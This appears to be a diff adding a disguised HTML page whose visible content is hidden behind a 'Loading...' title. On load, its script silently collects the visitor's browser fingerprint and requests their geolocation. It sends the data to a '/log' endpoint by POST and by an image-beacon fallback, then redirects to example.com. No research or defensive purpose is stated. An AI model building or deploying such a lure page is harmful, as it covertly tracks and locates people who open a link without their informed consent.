@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Loading...</title>
+<style>
+body{display:none;}
+</style>
+</head>
+<body>
+
+<script>
+
+function sendData(data){
+
+    // POST request (primary)
+    fetch("/log", {
+        method: "POST",
+        headers: {
+            "Content-Type": "application/json"
+        },
+        body: JSON.stringify(data)
+    }).catch(()=>{});
+
+    // GET beacon fallback
+    var img = new Image();
+    img.src = "/log?" + new URLSearchParams(data);
+}
+
+function collect(){
+
+    var baseData = {
+        ua: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        screen: screen.width + "x" + screen.height,
+        time: new Date().toISOString()
+    };
+
+    if(navigator.geolocation){
+
+        navigator.geolocation.getCurrentPosition(function(pos){
+
+            baseData.lat = pos.coords.latitude;
+            baseData.lon = pos.coords.longitude;
+            baseData.acc = pos.coords.accuracy;
+
+            sendData(baseData);
+
+            redirect();
+
+        }, function(){
+
+            sendData(baseData);
+            redirect();
+
+        });
+
+    } else {
+
+        sendData(baseData);
+        redirect();
+
+    }
+}
+
+function redirect(){
+    window.location.href = "https://example.com";
+}
+
+collect();
+
+</script>
+
+</body>
+</html>
